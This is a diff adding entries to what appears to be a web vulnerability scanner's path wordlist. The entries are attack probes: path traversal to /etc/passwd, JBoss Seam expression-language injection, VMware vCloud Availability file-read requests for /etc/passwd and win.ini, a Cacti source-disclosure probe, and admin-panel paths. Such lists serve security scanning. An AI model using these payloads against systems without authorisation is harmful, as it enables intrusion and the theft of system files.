@@ -314,3 +314,14 @@
 /bin/skin/..%252f/..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc/passwd
 /administrator/manifests/files/joomla.xml
 /static/js/../../../../../../../../../../../../../../etc/passwd
+/admin-console/login.seam?actionOutcome=/success.xhtml%3F{{marker}}%3D%23%7B{{first}}*{{second}}%7D
+/admin-console/index.seam?actionOutcome=/success.xhtml%3F{{marker}}%3D%23%7B{{first}}*{{second}}%7D
+/seam-booking/home.seam?actionOutcome=/success.xhtml%3F{{marker}}%3D%23%7B{{first}}*{{second}}%7D
+/ui/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///etc/passwd
+/ui/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///c%3a/windows/win.ini
+/vsphere-client/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///etc/passwd
+/vsphere-client/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///c%3a/windows/win.ini
+/config/list
+/admin/public/index.html
+/graph_image.php?local_graph_id=1&rra_id=0&show_source=1&graph_theme=midwinter/.
+/owa/
